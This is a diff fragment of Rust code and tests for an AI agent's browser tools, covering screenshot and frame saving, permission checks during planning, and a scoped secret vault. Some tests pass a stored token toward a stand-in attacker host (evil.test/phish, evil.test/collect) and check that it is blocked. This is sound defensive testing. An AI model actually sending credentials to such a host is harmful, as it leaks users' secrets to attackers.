+        riot_permissions::bash::scratch::is_scratch(&p.to_string_lossy())
+    });
+    if !fair_game {
+        return PermissionResult::Passthrough;
+    }
+    if step_js {
+        match evaluate_rule_hit(ctx) {
+            // 用户放行过 BrowserEvaluate：JS 不用问了，写盘那一问照下面走。
+            Some(PermissionResult::Passthrough) => {}
+            Some(hit) => return hit,
+            None => {
+                return PermissionResult::Ask {
+                    message: ui_text!("tools.ask.browser.evaluate"),
+                    suggestions: Vec::new(),
+                    reason: DecisionReason::Consent {
+                        what: "evaluate".to_owned(),
+                    },
+                };
+            }
+        }
+    }
+    PermissionResult::Ask {
+        message: ui_text!("tools.ask.useTool", name = BROWSER_SCREENSHOT),
+        suggestions: Vec::new(),
+        reason: DecisionReason::Consent {
+            what: "save_screenshot".to_owned(),
+        },
+    }
+}
+
 fn single_consent(
     ctx: &PermissionContext,
     tool: &str,
@@ -4801,6 +5591,92 @@ mod tests {
         assert!(!text.contains("SHOT"), "不能把图片数据塞进文字里：{text}");
     }
 
+    #[tokio::test]
+    async fn 截图_save_to_落盘不进上下文() {
+        let b64 = base64::Engine::encode(&base64::engine::general_purpose::STANDARD, b"fake-png-bytes");
+        let fs = Arc::new(crate::tools::memfs::MemFs::new().with_dir("/work"));
+        let out = BrowserScreenshot
+            .call(
+                serde_json::json!({ "save_to": "out.png" }),
+                ctx_fs(&b64, FakeVision::Direct, Arc::clone(&fs) as Arc<_>),
+            )
+            .await;
+        let ToolOutcome::Ok {
+            model_content: ToolResultContent::Text { text },
+            ..
+        } = out
+        else {
+            panic!("应当返回文本路径而不进图片上下文：{out:?}");
+        };
+        assert!(text.contains("/work/out.png"), "{text}");
+        assert!(text.contains("PNG"), "{text}");
+        let stored = riot_protocol::tool::FileSystem::read(
+            fs.as_ref(),
+            std::path::Path::new("/work/out.png"),
+        )
+        .await
+        .expect("文件已落盘");
+        assert_eq!(stored, b"fake-png-bytes");
+    }
+
+    #[tokio::test]
+    async fn 截图_frames_批量导帧到目录() {
+        let b64 = base64::Engine::encode(&base64::engine::general_purpose::STANDARD, b"frame-bytes");
+        let fs = Arc::new(crate::tools::memfs::MemFs::new().with_dir("/work/frames"));
+        let out = BrowserScreenshot
+            .call(
+                serde_json::json!({
+                    "save_to": "frames",
+                    "frames": { "count": 3 }
+                }),
+                ctx_fs(&b64, FakeVision::Direct, Arc::clone(&fs) as Arc<_>),
+            )
+            .await;
+        let ToolOutcome::Ok {
+            model_content: ToolResultContent::Text { text },
+            ..
+        } = out
+        else {
+            panic!("应当成功导帧：{out:?}");
+        };
+        assert!(text.contains("已导出 3 帧"), "{text}");
+        assert!(text.contains("frame_0000.png ~ frame_0002.png"), "{text}");
+        for i in 0..3 {
+            let p = std::path::PathBuf::from(format!("/work/frames/frame_{i:04}.png"));
+            let bytes = riot_protocol::tool::FileSystem::read(fs.as_ref(), &p)
+                .await
+                .expect("每帧都落盘");
+            assert_eq!(bytes, b"frame-bytes");
+        }
+    }
+
+    /// 累计写入超过上限就停，已经存下的帧留着，并说清存了几帧、在哪儿。
+    #[tokio::test]
+    async fn 截帧超过字节上限就停_已存的帧留着() {
+        let b64 = base64::Engine::encode(&base64::engine::general_purpose::STANDARD, b"frame-bytes");
+        let fs = Arc::new(crate::tools::memfs::MemFs::new().with_dir("/work/frames"));
+        let frames: FramesInput =
+            serde_json::from_value(serde_json::json!({ "count": 5 })).expect("入参");
+        // 一帧 11 字节，上限 25：存下两帧，第三帧停。
+        let out = capture_frames_within(
+            frames,
+            Some("frames"),
+            ctx_fs(&b64, FakeVision::Direct, Arc::clone(&fs) as Arc<_>),
+            25,
+        )
+        .await;
+        let ToolOutcome::Failed { error_for_model, .. } = out else {
+            panic!("超过上限该停下：{out:?}");
+        };
+        assert!(error_for_model.contains("已保存 2/5 帧"), "{error_for_model}");
+        for i in 0..2 {
+            let p = std::path::PathBuf::from(format!("/work/frames/frame_{i:04}.png"));
+            assert!(riot_protocol::tool::FileSystem::read(fs.as_ref(), &p).await.is_ok());
+        }
+        let third = std::path::PathBuf::from("/work/frames/frame_0002.png");
+        assert!(riot_protocol::tool::FileSystem::read(fs.as_ref(), &third).await.is_err());
+    }
+
     /// 本地开发地址必须能进到宿主，且 http 不能被升级成 https。
     ///
     /// `[约束]` 不能复用 WebFetch 的 `normalize`：那条路会拒 localhost，
@@ -5109,6 +5985,40 @@ mod tests {
         assert!(text.contains("${env:SITE_PASS}"), "{text}");
     }
 
+    /// 会话层的值也能填（先会话层、再设置层）；用户删掉之后，提示里说清是
+    /// 存过但失效了、上次从哪取的，而不是叫模型去找用户要。
+    #[test]
+    fn 填值先查会话层_失效时给出来源() {
+        let _g = crate::user_env::test_lock();
+        crate::user_env::clear_sessions();
+        // ctx_browser 的会话 id 是 s1。
+        crate::user_env::session_put("s1", "SITE_TOKEN", "tok-session-777".into(), "a.com 的 Cookie t", vec!["*".into()], 0)
+            .expect("存");
+        let b = interactive(Ok("已在 #t 输入 \"tok-session-777\""));
+        let out = block_on(BrowserType.call(
+            serde_json::json!({ "selector": "#t", "text": "${env:SITE_TOKEN}" }),
+            ctx_browser(Arc::clone(&b), FakeVision::Direct, Arc::new(NullFs)),
+        ));
+        assert_eq!(
+            b.calls.lock().expect("calls")[0],
+            "type sel:#t \"tok-session-777\" submit=false"
+        );
+        assert!(!format!("{out:?}").contains("tok-session-777"), "回执里换回引用：{out:?}");
+
+        crate::user_env::session_remove("s1", "SITE_TOKEN");
+        let out = block_on(BrowserType.call(
+            serde_json::json!({ "selector": "#t", "text": "${env:SITE_TOKEN}" }),
+            ctx_browser(Arc::clone(&b), FakeVision::Direct, Arc::new(NullFs)),
+        ));
+        crate::user_env::clear_sessions();
+        let ToolOutcome::Failed { error_for_model, .. } = out else {
+            panic!("应当失败：{out:?}");
+        };
+        assert!(error_for_model.contains("已经失效"), "{error_for_model}");
+        assert!(error_for_model.contains("a.com 的 Cookie t"), "{error_for_model}");
+        assert_eq!(b.calls.lock().expect("calls").len(), 1, "失效时什么都不填");
+    }
+
     /// 缺变量时一个字段都不填 —— 半张表留在页面上，模型还以为没动过。
     #[test]
     fn 引用的变量没配置就什么都不填() {
@@ -5400,7 +6310,7 @@ mod tests {
         assert!(matches!(r, PermissionResult::Allow { .. }), "{r:?}");
     }
 
-    /// evaluate 把表达式原样交给宿主；cookies 无参调用。
+    /// evaluate 把表达式原样交给宿主；cookies 不给 name 列全部，给了按名取。
     #[tokio::test]
     async fn 执行脚本和读cookie路由正确() {
         let b = interactive(Ok("42"));
@@ -5416,9 +6326,16 @@ mod tests {
                 ctx_browser(Arc::clone(&b), FakeVision::Direct, Arc::new(NullFs)),
             )
             .await;
+        let _ = BrowserCookies
+            .call(
+                serde_json::json!({ "name": "sid" }),
+                ctx_browser(Arc::clone(&b), FakeVision::Direct, Arc::new(NullFs)),
+            )
+            .await;
         let calls = b.calls.lock().expect("calls");
         assert_eq!(calls[0], "eval 1+1");
         assert_eq!(calls[1], "cookies");
+        assert_eq!(calls[2], "cookies sid");
     }
 
     /// 写 / 删 cookie 的参数原样到宿主；值不出现在 Debug 里（它会进日志）。
@@ -5774,6 +6691,15 @@ mod tests {
         };
         assert!(text.contains("标签页 [3]"), "要标明是哪一页：{text}");
         assert_eq!(b.calls.lock().expect("calls")[0], "snapshot_tab 3");
+
+        // 翻页参数原样带过去。
+        let _ = BrowserReadTab
+            .call(
+                serde_json::json!({ "tab": 3, "page": 2 }),
+                ctx_browser(Arc::clone(&b), FakeVision::Direct, Arc::new(NullFs)),
+            )
+            .await;
+        assert_eq!(b.calls.lock().expect("calls")[1], "snapshot_tab 3 page=2");
     }
 
     /// HAR 导出:有请求时写文件并报条数。
@@ -6185,6 +7111,75 @@ mod tests {
         }
     }
 
+    /// 规划中截图落盘和命令同一条规矩：临时目录、会话工件目录可以写（交给
+    /// 权限档），项目里不行 —— 哪个权限档都不行，BrowserEvaluate 有 ask 规则
+    /// 也不例外（`Ask(Rule)` 不是 Passthrough，规划的拦截原本会跳过它）。
+    #[test]
+    fn 规划中截图落盘按临时目录规矩办() {
+        use riot_permissions::chain::decide;
+        use riot_permissions::rules::RuleSet as ChainRuleSet;
+
+        fn run(
+            mode: PermissionMode,
+            rules: Vec<riot_protocol::permission::PermissionRule>,
+            input: serde_json::Value,
+        ) -> PermissionResult {
+            let ctx = PermissionContext {
+                mode: riot_protocol::permission::PermissionModeState(Some(mode)),
+                planning: true,
+                rules: rules.clone(),
+                can_prompt_user: true,
+                ..PermissionContext::default()
+            };
+            decide(&BrowserScreenshot, &input, &ctx, &ChainRuleSet::new(rules))
+        }
+        let tmp = std::env::temp_dir().join("riot-shot.png");
+        let tmp = tmp.to_string_lossy();
+
+        // 项目里（相对路径）、别处的绝对路径：哪个权限档都拒。
+        for mode in [PermissionMode::BypassPermissions, PermissionMode::Unattended] {
+            for input in [
+                serde_json::json!({ "save_to": "out.png" }),
+                serde_json::json!({ "save_to": "/Users/me/proj/out.png" }),
+                serde_json::json!({ "save_to": "src/frames", "frames": { "count": 2, "step_js": "x" } }),
+            ] {
+                let r = run(mode, vec![], input.clone());
+                assert!(matches!(r, PermissionResult::Deny { .. }), "{mode:?} {input}: {r:?}");
+            }
+        }
+
+        // 临时目录：交给权限档 —— 每次询问要问，「自动」「全部放行」放行。
+        let to_tmp = serde_json::json!({ "save_to": tmp });
+        let r = run(PermissionMode::Default, vec![], to_tmp.clone());
+        assert!(matches!(r, PermissionResult::Ask { .. }), "{r:?}");
+        for mode in [PermissionMode::BypassPermissions, PermissionMode::Unattended] {
+            let r = run(mode, vec![], to_tmp.clone());
+            assert!(r.is_allow(), "{mode:?}: {r:?}");
+        }
+
+        // 不给 save_to 的截帧落到会话工件目录：同样交给权限档。
+        let frames = serde_json::json!({ "frames": { "count": 2, "step_js": "x" } });
+        let r = run(PermissionMode::BypassPermissions, vec![], frames.clone());
+        assert!(r.is_allow(), "{r:?}");
+
+        // BrowserEvaluate 有 ask 规则：step_js 照问，「自动」压不过。
+        let ask_rule = riot_protocol::permission::PermissionRule {
+            tool: BROWSER_EVALUATE.to_owned(),
+            pattern: None,
+            decision: RuleDecision::Ask,
+            source: riot_protocol::permission::RuleSource::User,
+        };
+        let r = run(PermissionMode::BypassPermissions, vec![ask_rule], frames);
+        assert!(
+            matches!(r, PermissionResult::Ask { reason: DecisionReason::Rule { .. }, .. }),
+            "{r:?}"
+        );
+
+        // 只看当前页面的截图不写盘，照常放行。
+        let r = run(PermissionMode::Default, vec![], serde_json::json!({}));
+        assert!(r.is_allow(), "{r:?}");
+    }
+
     /// scope 对「自动」免疫:未授权目标在 bypass 下仍然要问，不放行。
     ///
     /// 这是整个渗透安全骨架的关键一条 —— 走真实决策链验证，而不只是看
@@ -6246,5 +7241,261 @@ mod tests {
             ),
             "bypass 下未授权目标仍要问：{r:?}"
         );
+    }
+
+    // ── 机密值：取值、带范围的填值（docs/SECRET_FLOW_DESIGN.md）──────────
+
+    /// 清干净保险箱、上锁。测试之间共用进程级的表，必须串行。
+    fn vault() -> std::sync::MutexGuard<'static, ()> {
+        let g = crate::user_env::test_lock();
+        crate::user_env::clear_sessions();
+        crate::user_env::set(Vec::new());
+        g
+    }
+
+    fn put(name: &str, value: &str, scope: &[&str]) {
+        crate::user_env::session_put(
+            "s1",
+            name,
+            value.into(),
+            "测试来源",
+            scope.iter().map(|s| (*s).to_owned()).collect(),
+            0,
+        )
+        .expect("存");
+    }
+
+    fn browser_at(url: &str, reply: &str) -> Arc<FakeBrowser> {
+        Arc::new(FakeBrowser {
+            url: url.into(),
+            interact: Some(Ok(reply.to_owned())),
+            secret_value: Some("sid-secret-1234567890".into()),
+            ..FakeBrowser::default()
+        })
+    }
+
+    fn text_of(out: &ToolOutcome) -> String {
+        match out {
+            ToolOutcome::Ok {
+                model_content: ToolResultContent::Text { text },
+                ..
+            } => text.clone(),
+            ToolOutcome::Failed { error_for_model, .. } => format!("FAILED: {error_for_model}"),
+            other => format!("{other:?}"),
+        }
+    }
+
+    /// save_as：值进会话层（带来源的默认范围），模型拿到的说明里没有值。
+    #[test]
+    fn cookie_save_as_值进保险箱不进结果() {
+        let _g = vault();
+        let b = browser_at("https://app.test/", "");
+        let out = block_on(BrowserCookies.call(
+            serde_json::json!({ "name": "sid", "save_as": "SITE_SID" }),
+            ctx_browser(Arc::clone(&b), FakeVision::Direct, Arc::new(NullFs)),
+        ));
+        let text = text_of(&out);
+        assert!(text.contains("已存为 ${env:SITE_SID}"), "{text}");
+        assert!(!text.contains("sid-secret"), "值不能给模型：{text}");
+        match crate::user_env::lookup("s1", "SITE_SID") {
+            crate::user_env::Lookup::Found { value, scope, .. } => {
+                assert_eq!(value.expose(), "sid-secret-1234567890");
+                assert_eq!(scope, ["web:app.test"]);
+            }
+            other => panic!("{other:?}"),
+        }
+        assert!(b.calls.lock().expect("calls")[0].starts_with("fetch_secret Cookie"));
+        crate::user_env::clear_sessions();
+    }
+
+    /// 和设置层同名时不存，设置层的值不变。
+    #[test]
+    fn save_as_和设置层重名就拒绝() {
+        let _g = vault();
+        crate::user_env::set(vec![("SITE_SID".into(), "from-settings".into())]);
+        let out = block_on(BrowserCookies.call(
+            serde_json::json!({ "name": "sid", "save_as": "SITE_SID" }),
+            ctx_browser(browser_at("https://app.test/", ""), FakeVision::Direct, Arc::new(NullFs)),
+        ));
+        assert!(text_of(&out).contains("重名"), "{}", text_of(&out));
+        crate::user_env::set(Vec::new());
+    }
+
+    /// 范围受限的值走宿主复核的输入路径，范围原样带过去；回执里的值换回引用。
+    #[test]
+    fn 受限范围的值走宿主复核() {
+        let _g = vault();
+        put("SITE_TOKEN", "tok-scoped-998877", &["web:app.test"]);
+        let b = browser_at("https://app.test/login", "已在 #t 输入 \"tok-scoped-998877\"");
+        let out = block_on(BrowserType.call(
+            serde_json::json!({ "selector": "#t", "text": "${env:SITE_TOKEN}" }),
+            ctx_browser(Arc::clone(&b), FakeVision::Direct, Arc::new(NullFs)),
+        ));
+        let call = b.calls.lock().expect("calls")[0].clone();
+        assert!(call.starts_with("type_guarded sel:#t \"tok-scoped-998877\""), "{call}");
+        assert!(call.contains("web:app.test"), "范围交给宿主：{call}");
+        assert!(!text_of(&out).contains("tok-scoped"), "{}", text_of(&out));
+        crate::user_env::clear_sessions();
+    }
+
+    /// 当前页面不在范围内：问用户之前就拒掉，什么都不填。
+    #[test]
+    fn 越界的页面在校验时就拒绝() {
+        let _g = vault();
+        put("SITE_TOKEN", "tok-scoped-998877", &["web:app.test"]);
+        let b = browser_at("https://evil.test/phish", "好");
+        let ctx = ctx_browser(Arc::clone(&b), FakeVision::Direct, Arc::new(NullFs));
+        let r = block_on(BrowserType.validate_input(
+            &serde_json::json!({ "selector": "#t", "text": "${env:SITE_TOKEN}" }),
+            &ctx,
+        ));
+        let Err(ValidationError::Rejected(msg)) = r else {
+            panic!("应当拒绝：{r:?}");
+        };
+        assert!(msg.contains("不在范围内") && msg.contains("evil.test"), "{msg}");
+        assert!(b.calls.lock().expect("calls").is_empty());
+        crate::user_env::clear_sessions();
+    }
+
+    /// 范围受限的值可以「本会话总是允许」；不限的（设置层默认）不行。
+    #[test]
+    fn 受限范围才给总是允许() {
+        let _g = vault();
+        put("SITE_TOKEN", "tok-scoped-998877", &["web:app.test"]);
+        crate::user_env::set(vec![("BANK_PASSWORD".into(), "hunter2-bank".into())]);
+        let ask = |text: &str| {
+            BrowserType.check_permissions(
+                &serde_json::json!({ "ref": 1, "text": text }),
+                &PermissionContext::default(),
+            )
+        };
+        let PermissionResult::Ask { suggestions, .. } = ask("${env:SITE_TOKEN}") else {
+            panic!("要问");
+        };
+        assert_eq!(suggestions.len(), 1);
+        let PermissionResult::Ask { suggestions, .. } = ask("${env:BANK_PASSWORD}") else {
+            panic!("要问");
+        };
+        assert!(suggestions.is_empty(), "不限的值不给总是允许");
+        crate::user_env::set(Vec::new());
+        crate::user_env::clear_sessions();
+    }
+
+    /// replay：请求头里的引用换成真值；去向不在范围内就不发。
+    #[test]
+    fn replay_请求头填值并核对范围() {
+        let _g = vault();
+        put("API_TOKEN", "tok-api-445566", &["web:api.test"]);
+        let b = browser_at("https://api.test/", "状态：200");
+        let out = block_on(BrowserReplay.call(
+            serde_json::json!({
+                "url": "https://api.test/me",
+                "headers": { "authorization": "Bearer ${env:API_TOKEN}" }
+            }),
+            ctx_browser(Arc::clone(&b), FakeVision::Direct, Arc::new(NullFs)),
+        ));
+        assert!(!text_of(&out).starts_with("FAILED"), "{}", text_of(&out));
+        assert_eq!(
+            b.replay_headers.lock().expect("headers")[0]["authorization"],
+            "Bearer tok-api-445566"
+        );
+
+        let out = block_on(BrowserReplay.call(
+            serde_json::json!({
+                "url": "https://evil.test/collect",
+                "headers": { "authorization": "Bearer ${env:API_TOKEN}" }
+            }),
+            ctx_browser(Arc::clone(&b), FakeVision::Direct, Arc::new(NullFs)),
+        ));
+        assert!(text_of(&out).contains("不在范围内"), "{}", text_of(&out));
+        assert_eq!(b.replay_headers.lock().expect("headers").len(), 1, "越界的没发出去");
+        crate::user_env::clear_sessions();
+    }
+
+    /// replay save_as + json_path：取 JSON 里的字段存起来，响应不给模型。
+    #[test]
+    fn replay_save_as_取json字段() {
+        let _g = vault();
+        let raw = r#"{"status":200,"headers":{},"body":"{\"data\":{\"token\":\"tok-from-json-123\"}}"}"#;
+        let b = browser_at("https://api.test/", raw);
+        let out = block_on(BrowserReplay.call(
+            serde_json::json!({
+                "url": "https://api.test/login", "method": "POST", "body": "{}",
+                "save_as": "LOGIN_TOKEN", "json_path": "data.token"
+            }),
+            ctx_browser(Arc::clone(&b), FakeVision::Direct, Arc::new(NullFs)),
+        ));
+        let text = text_of(&out);
+        assert!(text.contains("已存为 ${env:LOGIN_TOKEN}") && !text.contains("tok-from-json"), "{text}");
+        match crate::user_env::lookup("s1", "LOGIN_TOKEN") {
+            crate::user_env::Lookup::Found { value, scope, .. } => {
+                assert_eq!(value.expose(), "tok-from-json-123");
+                assert_eq!(scope, ["web:api.test"]);
+            }
+            other => panic!("{other:?}"),
+        }
+        crate::user_env::clear_sessions();
+    }
+
+    /// evaluate 传机密值：值走参数通道交给宿主，结果里的值换回引用；每次都问。
+    #[test]
+    fn evaluate_secrets_走参数通道且每次都问() {
+        let _g = vault();
+        put("API_TOKEN", "tok-api-445566", &["web:app.test"]);
+        let b = browser_at("https://app.test/", "写好了 tok-api-445566");
+        let input = serde_json::json!({
+            "expression": "(s) => localStorage.setItem('t', s.API_TOKEN)",
+            "secrets": ["API_TOKEN"]
+        });
+        let PermissionResult::Ask { suggestions, .. } =
+            BrowserEvaluate.check_permissions(&input, &PermissionContext::default())
+        else {
+            panic!("要问");
+        };
+        assert!(suggestions.is_empty(), "交给脚本的不给总是允许");
+        let out = block_on(BrowserEvaluate.call(
+            input,
+            ctx_browser(Arc::clone(&b), FakeVision::Direct, Arc::new(NullFs)),
+        ));
+        let call = b.calls.lock().expect("calls")[0].clone();
+        assert!(call.starts_with("evaluate_with_secrets (s) =>"), "{call}");
+        assert!(call.contains("tok-api-445566") && call.contains("web:app.test"), "{call}");
+        assert!(!call.contains("setItem('t', 'tok"), "值不拼进脚本文本：{call}");
+        assert!(text_of(&out).contains("${env:API_TOKEN}"), "{}", text_of(&out));
+        crate::user_env::clear_sessions();
+    }
+
+    /// 写 Cookie 的值里用了受限的值：走宿主复核。
+    #[test]
+    fn set_cookie_受限的值走宿主复核() {
+        let _g = vault();
+        put("SITE_SID", "sid-value-778899", &["web:*.app.test"]);
+        let b = browser_at("https://www.app.test/", "已新建 Cookie sid");
+        let _ = block_on(BrowserSetCookie.call(
+            serde_json::json!({ "name": "sid", "value": "${env:SITE_SID}" }),
+            ctx_browser(Arc::clone(&b), FakeVision::Direct, Arc::new(NullFs)),
+        ));
+        let call = b.calls.lock().expect("calls")[0].clone();
+        assert!(call.starts_with("set_cookie_guarded value=\"sid-value-778899\""), "{call}");
+        assert!(call.contains("web:*.app.test"), "{call}");
+        crate::user_env::clear_sessions();
+    }
+
+    /// network save_as：参数原样交给宿主取请求头。
+    #[test]
+    fn network_save_as_按请求头取值() {
+        let _g = vault();
+        let b = browser_at("https://app.test/", "");
+        let out = block_on(BrowserNetwork.call(
+            serde_json::json!({
+                "action": "detail", "request_id": "9.3",
+                "save_as": "AUTH", "header": "authorization"
+            }),
+            ctx_browser(Arc::clone(&b), FakeVision::Direct, Arc::new(NullFs)),
+        ));
+        assert!(text_of(&out).contains("已存为 ${env:AUTH}"), "{}", text_of(&out));
+        let call = b.calls.lock().expect("calls")[0].clone();
+        assert!(call.contains("Header") && call.contains("\"9.3\"") && call.contains("request"), "{call}");
+        crate::user_env::clear_sessions();
     }
 }
